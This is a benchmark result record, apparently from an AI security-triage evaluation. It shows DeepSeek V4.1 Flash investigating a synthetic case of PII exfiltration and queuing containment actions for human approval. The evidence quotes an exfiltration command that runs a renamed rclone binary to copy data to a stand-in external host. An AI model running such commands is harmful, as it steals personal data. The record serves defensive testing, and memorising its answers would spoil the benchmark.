@@ -1,0 +1,236 @@
+{
+  "suite_version": "2026.12.v1",
+  "cache_key": "3c51cab0816097c8",
+  "timestamp_utc": "2026-12-28T11:39:06.980351+00:00",
+  "model_id": "workers-ai/@cf/deepseek-ai/deepseek-v4.1-flash-1017",
+  "model_slug": "cf-deepseek-v4.1-flash",
+  "model_display_name": "DeepSeek V4.1 Flash",
+  "provider": "workers-ai",
+  "track": "case_shadow",
+  "scenario_id": "ta0010_tp_rclone_unauthorized_cloud_exfil",
+  "tactic_id": "TA0010",
+  "tactic_name": "Exfiltration",
+  "ground_truth_label": "true_positive",
+  "status": "ok",
+  "error": null,
+  "raw_decision": {
+    "disposition": "true_positive",
+    "confidence": 0.97,
+    "recommended_severity": "critical",
+    "tactic_id": "TA0010",
+    "technique_ids": [
+      "T1567.002",
+      "T1036.005",
+      "T1036",
+      "T1530"
+    ],
+    "cited_evidence_ids": [
+      "ev_ta0010_tp_001",
+      "ev_ta0010_tp_002",
+      "ev_ta0010_tp_003",
+      "ev_ta0010_tp_004"
+    ],
+    "key_evidence": [
+      "EDR enrichment: original_filename='rclone', executed_filename='svcupd', destination_sanctioned=false, dlp_approval_ticket=null",
+      "ev_ta0010_tp_002: /tmp/svcupd copy /mnt/warehouse/pii_exports drop_remote:exfil-991 --transfers 16 --no-check-certificate (parent bash, actor e.wright)",
+      "ev_ta0010_tp_001: bulk read of /mnt/warehouse/pii_exports/customers_2026.parquet PII export",
+      "ev_ta0010_tp_003: DNS resolution of s3-drop-991.external-cloud.example -> 198.51.100.233",
+      "ev_ta0010_tp_004: 14.2 GB outbound TLS from wkstn-data-009 (10.26.4.9) to unsanctioned 198.51.100.233:443",
+      "Baseline: 7.5 sigma, 0% peer prevalence, novel destination and command; watchlist tags rclone-renamed-binary, pii-exfiltration",
+      "No DLP approval ticket or change record found in telemetry"
+    ],
+    "recommended_action": "Approve containment: isolate wkstn-data-009, suspend e.wright, block 198.51.100.233, and escalate to DLP/legal for PII breach assessment and notification.",
+    "rationale": "Strongest benign explanation — an authorized data-engineering export or maintenance job — was tested and rejected. The EDR enrichment shows the executed binary 'svcupd' is actually rclone (original_filename='rclone'), the destination is unsanctioned, and no DLP approval ticket exists. The command line explicitly targets a remote named 'exfil-991' with --no-check-certificate, and the actor e.wright performed a bulk read of PII parquet exports immediately before a 14.2 GB TLS transfer to 198.51.100.233. The 7.5-sigma, 0%-prevalence baseline confirms this is anomalous versus the data-engineering peer group. Surrounding events (dbt test, pypi/github DNS, falcon heartbeat) are routine noise and do not explain the transfer. This is confirmed malicious exfiltration of PII (TA0010, T1567.002 web service exfil, T1036 masquerading, T1530 data from information repositories)."
+  },
+  "scores": {
+    "overall": 1.0,
+    "decision_correct": true,
+    "decision_score": 1.0,
+    "false_positive": false,
+    "false_negative": false,
+    "evidence_grounding": 1.0,
+    "hallucinated_citations": 0,
+    "cited_valid_ids": [
+      "ev_ta0010_tp_001",
+      "ev_ta0010_tp_002",
+      "ev_ta0010_tp_003",
+      "ev_ta0010_tp_004"
+    ],
+    "cited_invalid_ids": [],
+    "mitre_accuracy": 1.0,
+    "query_validity": 1.0,
+    "brier_score": 0.0009,
+    "soar_safety": 1.0,
+    "soar_violation": false,
+    "tool_calls_total": 12,
+    "notes": []
+  },
+  "usage": {
+    "prompt_tokens": 41074,
+    "completion_tokens": 2271,
+    "cached_tokens": 34112,
+    "neurons": 456.2245864868164,
+    "cost_usd": 0.005018470000000001,
+    "api_calls": 6,
+    "latency_ms": 18122.96
+  },
+  "trace": [
+    {
+      "turn": 1,
+      "tool_name": "get_edr_context",
+      "arguments": {},
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"original_filename\": \"rclone\", \"executed_filename\": \"svcupd\", \"dlp_approval_ticket\": null, \"destination_sanctioned\": false}"
+    },
+    {
+      "turn": 1,
+      "tool_name": "get_entity_history",
+      "arguments": {
+        "entity_value": "wkstn-data-009"
+      },
+      "ok": true,
+      "row_count": 10,
+      "output_preview": "{\"entity\": \"wkstn-data-009\", \"event_count\": 10, \"first_seen\": \"2026-12-27T22:02:11Z\", \"last_seen\": \"2026-12-27T22:43:15Z\", \"log_sources\": [\"crowdstrike_edr\", \"linux_auditd\", \"palo_alto_ngfw\", \"zeek_dns\"], \"event_ids\": [\"ev_ta0010_tp_001\", \""
+    },
+    {
+      "turn": 2,
+      "tool_name": "run_sql",
+      "arguments": {
+        "sql": "SELECT id, timestamp, class_uid, \"metadata.log_source\" AS log_source, \"device.hostname\" AS host, \"actor.user.name\" AS actor, \"process.name\" AS proc, \"process.cmd_line\" AS cmd, \"process.parent_process.name\" AS parent, \"file.path\" AS fpath, \"file.hashes.sha256\" AS sha256, \"dst_endpoint.ip\" AS dst_ip, \"dst_endpoint.port\" AS dst_port, \"query.hostname\" AS qhost, message FROM events WHERE \"device.hostname\"='wkstn-data-009' OR \"src_endpoint.hostname\"='wkstn-data-009' ORDER BY timestamp"
+      },
+      "ok": true,
+      "row_count": 10,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0010_tp_001\", \"timestamp\": \"2026-12-27T22:02:11Z\", \"class_uid\": 1001, \"log_source\": \"linux_auditd\", \"host\": \"wkstn-data-009\", \"actor\": \"e.wright\", \"proc\": \"svcupd\", \"cmd\": null, \"parent\": null, \"fpath\": \"/"
+    },
+    {
+      "turn": 2,
+      "tool_name": "get_entity_history",
+      "arguments": {
+        "entity_value": "e.wright@acme-corp.example"
+      },
+      "ok": true,
+      "row_count": 0,
+      "output_preview": "{\"entity\": \"e.wright@acme-corp.example\", \"event_count\": 0, \"first_seen\": null, \"last_seen\": null, \"log_sources\": [], \"event_ids\": [], \"timeline\": []}"
+    },
+    {
+      "turn": 3,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "\"198.51.100.233\" OR \"s3-drop-991.external-cloud.example\" OR \"svcupd\" OR \"rclone\"",
+        "limit": 50
+      },
+      "ok": true,
+      "row_count": 4,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0010_tp_001\", \"time\": \"2026-12-27T22:02:11Z\", \"timestamp\": \"2026-12-27T22:02:11Z\", \"class_uid\": 1001, \"category_uid\": 1, \"activity_id\": 2, \"status_id\": 1, \"severity_id\": 4, \"metadata_log_source\": \"linux_au"
+    },
+    {
+      "turn": 3,
+      "tool_name": "run_sql",
+      "arguments": {
+        "sql": "SELECT id, timestamp, \"metadata.log_source\" AS log_source, \"device.hostname\" AS host, \"actor.user.name\" AS actor, \"process.name\" AS proc, message FROM events WHERE message ILIKE '%approv%' OR message ILIKE '%ticket%' OR message ILIKE '%sanction%' OR message ILIKE '%dlp%' OR message ILIKE '%change%' ORDER BY timestamp"
+      },
+      "ok": true,
+      "row_count": 3,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0010_tp_002\", \"timestamp\": \"2026-12-27T22:02:14Z\", \"log_source\": \"crowdstrike_edr\", \"host\": \"wkstn-data-009\", \"actor\": \"e.wright\", \"proc\": \"svcupd\", \"message\": \"Renamed rclone binary /tmp/svcupd launched s"
+    },
+    {
+      "turn": 4,
+      "tool_name": "get_entity_history",
+      "arguments": {
+        "entity_value": "198.51.100.233"
+      },
+      "ok": true,
+      "row_count": 2,
+      "output_preview": "{\"entity\": \"198.51.100.233\", \"event_count\": 2, \"first_seen\": \"2026-12-27T22:02:15Z\", \"last_seen\": \"2026-12-27T22:18:40Z\", \"log_sources\": [\"palo_alto_ngfw\", \"zeek_dns\"], \"event_ids\": [\"ev_ta0010_tp_003\", \"ev_ta0010_tp_004\"], \"timeline\": [{\"i"
+    },
+    {
+      "turn": 5,
+      "tool_name": "propose_soar_action",
+      "arguments": {
+        "action": "crowdstrike.contain_host",
+        "target": "wkstn-data-009",
+        "rationale": "Confirmed active exfiltration: renamed rclone binary /tmp/svcupd (original filename 'rclone') executed 'copy /mnt/warehouse/pii_exports drop_remote:exfil-991 --transfers 16 --no-check-certificate' (ev_ta0010_tp_002), followed by 14.2 GB outbound TLS to unsanctioned 198.51.100.233:443 (ev_ta0010_tp_004). No DLP approval ticket exists. Containment stops further data loss.",
+        "requires_approval": true
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"ok\": true, \"status\": \"queued_for_review\", \"action\": \"crowdstrike.contain_host\", \"target\": \"wkstn-data-009\", \"requires_approval\": true}"
+    },
+    {
+      "turn": 5,
+      "tool_name": "propose_soar_action",
+      "arguments": {
+        "action": "okta.suspend_user",
+        "target": "e.wright@acme-corp.example",
+        "rationale": "Account e.wright initiated the bulk PII read (ev_ta0010_tp_001) and the rclone exfiltration command (ev_ta0010_tp_002) to an unsanctioned external S3 endpoint. Suspending the identity prevents re-authentication and further exfiltration from other hosts.",
+        "requires_approval": true
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"ok\": true, \"status\": \"queued_for_review\", \"action\": \"okta.suspend_user\", \"target\": \"e.wright@acme-corp.example\", \"requires_approval\": true}"
+    },
+    {
+      "turn": 5,
+      "tool_name": "propose_soar_action",
+      "arguments": {
+        "action": "akamai.block_ip",
+        "target": "198.51.100.233",
+        "rationale": "198.51.100.233 is the unsanctioned exfiltration destination (s3-drop-991.external-cloud.example) that received 14.2 GB of PII warehouse exports (ev_ta0010_tp_003, ev_ta0010_tp_004). Blocking egress prevents further transfer.",
+        "requires_approval": true
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"ok\": true, \"status\": \"queued_for_review\", \"action\": \"akamai.block_ip\", \"target\": \"198.51.100.233\", \"requires_approval\": true}"
+    },
+    {
+      "turn": 5,
+      "tool_name": "propose_soar_action",
+      "arguments": {
+        "action": "case.add_tag",
+        "target": "pii-exfiltration",
+        "rationale": "Confirmed PII exfiltration via renamed rclone to unsanctioned external cloud storage; tag for incident tracking and DLP/legal escalation.",
+        "requires_approval": false
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"ok\": true, \"status\": \"queued_for_review\", \"action\": \"case.add_tag\", \"target\": \"pii-exfiltration\", \"requires_approval\": false}"
+    },
+    {
+      "turn": 6,
+      "tool_name": "submit_case_verdict",
+      "arguments": {
+        "disposition": "true_positive",
+        "confidence": 0.97,
+        "recommended_severity": "critical",
+        "tactic_id": "TA0010",
+        "technique_ids": [
+          "T1567.002",
+          "T1036.005",
+          "T1036",
+          "T1530"
+        ],
+        "cited_evidence_ids": [
+          "ev_ta0010_tp_001",
+          "ev_ta0010_tp_002",
+          "ev_ta0010_tp_003",
+          "ev_ta0010_tp_004"
+        ],
+        "key_evidence": [
+          "EDR enrichment: original_filename='rclone', executed_filename='svcupd', destination_sanctioned=false, dlp_approval_ticket=null",
+          "ev_ta0010_tp_002: /tmp/svcupd copy /mnt/warehouse/pii_exports drop_remote:exfil-991 --transfers 16 --no-check-certificate (parent bash, actor e.wright)",
+          "ev_ta0010_tp_001: bulk read of /mnt/warehouse/pii_exports/customers_2026.parquet PII export",
+          "ev_ta0010_tp_003: DNS resolution of s3-drop-991.external-cloud.example -> 198.51.100.233",
+          "ev_ta0010_tp_004: 14.2 GB outbound TLS from wkstn-data-009 (10.26.4.9) to unsanctioned 198.51.100.233:443",
+          "Baseline: 7.5 sigma, 0% peer prevalence, novel destination and command; watchlist tags rclone-renamed-binary, pii-exfiltration",
+          "No DLP approval ticket or change record found in telemetry"
+        ],
+        "recommended_action": "Approve containment: isolate wkstn-data-009, suspend e.wright, block 198.51.100.233, and escalate to DLP/legal for PII breach assessment and notification.",
+        "rationale": "Strongest benign explanation — an authorized data-engineering export or maintenance job — was tested and rejected. The EDR enrichment shows the executed binary 'svcupd' is actually rclone (original_filename='rclone'), the destination is unsanctioned, and no DLP approval ticket exists. The command line explicitly targets a remote named 'exfil-991' with --no-check-certificate, and the actor e.wright performed a bulk read of PII parquet exports immediately before a 14.2 GB TLS transfer to 198.51.100.233. The 7.5-sigma, 0%-prevalence baseline confirms this is anomalous versus the data-engineering peer group. Surrounding events (dbt test, pypi/github DNS, falcon heartbeat) are routine noise and do not explain the transfer. This is confirmed malicious exfiltration of PII (TA0010, T1567.002 web service exfil, T1036 masquerading, T1530 data from information repositories)."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Terminal verdict submitted."
+    }
+  ]
+}
